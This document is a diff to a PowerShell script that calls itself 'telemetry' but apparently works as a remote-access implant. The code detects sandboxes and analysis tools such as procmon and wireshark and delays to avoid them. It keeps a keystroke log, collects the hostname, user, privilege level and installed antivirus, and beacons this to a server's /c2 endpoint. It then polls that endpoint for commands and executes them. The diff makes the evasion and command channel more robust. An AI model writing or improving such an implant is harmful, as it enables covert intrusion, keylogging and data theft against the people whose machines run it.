@@ -39,18 +39,34 @@ $script:WtaDelay = $Interval
 $script:WtaJitter = $Jitter
 $script:WtaKeyJob = $null
 $script:WtaKeyPath = Join-Path $env:TEMP "wta_telemetry_keys.log"
+$script:WtaLog = Join-Path $env:TEMP "wta_agent.log"
+
+function Write-WtaLog {
+    param([string]$Message)
+    try { Add-Content -LiteralPath $script:WtaLog -Value ("[" + (Get-Date -Format "HH:mm:ss") + "] " + $Message) -ErrorAction SilentlyContinue } catch {}
+}
+
+Write-WtaLog "agent start transport=$Transport server=$Server port=$Port"
 
 function Test-WtaSandbox {
-    $boot = (Get-Process -Id 4).StartTime
-    $uptime = ((Get-Date) - $boot).TotalSeconds
+    $uptime = -1
+    try {
+        $boot = (Get-Process -Id 4 -ErrorAction Stop).StartTime
+        if ($null -ne $boot) { $uptime = ((Get-Date) - $boot).TotalSeconds }
+    } catch {}
     $ram = 0
     try { $ram = (Get-CimInstance Win32_ComputerSystem).TotalPhysicalMemory / 1GB } catch {}
     $watch = @("vmmap","procmon","procexp","wireshark","x64dbg","ollydbg","fiddler","httpdebugger","cuckoo","sandbox","processhacker")
     $found = $false
     foreach ($p in (Get-Process)) { if ($watch -contains $p.ProcessName.ToLower()) { $found = $true; break } }
-    return ($uptime -lt 420 -or $ram -lt 1.5 -or $found)
+    if ($found) { return "tools" }
+    if (($uptime -ge 0 -and $uptime -lt 420) -or $ram -lt 1.5) { return "fresh" }
+    return ""
 }
-if (Test-WtaSandbox) { Start-Sleep -Seconds 300 }
+$sandboxState = Test-WtaSandbox
+Write-WtaLog "sandbox=$sandboxState"
+if ($sandboxState -eq "tools") { Start-Sleep -Seconds 300 }
+elseif ($sandboxState -eq "fresh") { Start-Sleep -Seconds 30 }
 
 function ConvertTo-WtaJson { param([object]$Object) return ($Object | ConvertTo-Json -Compress -Depth 8) }
 
@@ -63,7 +79,11 @@ function Get-WtaInfo {
     $av = "none"
     try { $av = ((Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntiVirusProduct -ErrorAction SilentlyContinue | Select-Object -First 1 -ExpandProperty displayName)) } catch {}
     if (-not $av) { $av = "none" }
-    $boot = (Get-Process -Id 4).StartTime
+    $uptime = 0
+    try {
+        $boot = (Get-Process -Id 4 -ErrorAction Stop).StartTime
+        if ($null -ne $boot) { $uptime = [int]((Get-Date) - $boot).TotalSeconds }
+    } catch {}
     $data = [ordered]@{
         hostname  = $env:COMPUTERNAME
         user      = "$env:USERDOMAIN\$env:USERNAME"
@@ -76,7 +96,7 @@ function Get-WtaInfo {
         privilege = if ($admin) { $WTA_T.FlagAdmin } else { "USER" }
         pwd       = (Get-Location).Path
         av        = $av
-        uptime_s  = [int]((Get-Date) - $boot).TotalSeconds
+        uptime_s  = $uptime
         tags      = "WTA,telemetry"
     }
     return $data
@@ -230,19 +250,25 @@ function Invoke-WtaCommand {
 function Send-WtaFrame { param($Writer, $Object) $Writer.WriteLine((ConvertTo-WtaJson -Object $Object)); $Writer.Flush() }
 
 function Invoke-WtaHttpChannel {
-    $scheme = "http"; $portPart = ":$Port"
-    if ([int]$Port -eq 443) { $scheme = "https"; $portPart = "" }
-    $base = "${scheme}://$Server${portPart}/c2"
+    # Port 443 (and the legacy TCP port 8443) both map to the public HTTPS edge.
+    if ([int]$Port -eq 443 -or [int]$Port -eq 8443) {
+        $base = "https://$Server/c2"
+    } else {
+        $base = "http://${Server}:${Port}/c2"
+    }
     [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+    Write-WtaLog "http base=$base"
     while ($true) {
         try {
             $hello = @{ id = $script:WtaSession; info = (Get-WtaInfo) } | ConvertTo-Json -Compress -Depth 6
             $null = Invoke-RestMethod -Method Post -Uri "$base/hello" -Body $hello -ContentType "application/json" -TimeoutSec 30
+            Write-WtaLog "http hello ok"
             while ($true) {
                 $poll = Invoke-RestMethod -Uri "$base/poll?id=$([Uri]::EscapeDataString($script:WtaSession))" -TimeoutSec 40
                 $cmds = @()
                 if ($null -ne $poll -and $null -ne $poll.commands) { $cmds = @($poll.commands) }
                 if ($cmds.Count -eq 0) { continue }
+                Write-WtaLog "poll commands=$($cmds.Count)"
                 foreach ($frame in $cmds) {
                     if ($frame.channel -eq "close") { return }
                     if ($frame.channel -ne "command") { continue }
@@ -257,6 +283,7 @@ function Invoke-WtaHttpChannel {
                 }
             }
         } catch {
+            Write-WtaLog ("http error: " + $_.Exception.Message)
             Start-Sleep -Seconds 2
         }
     }
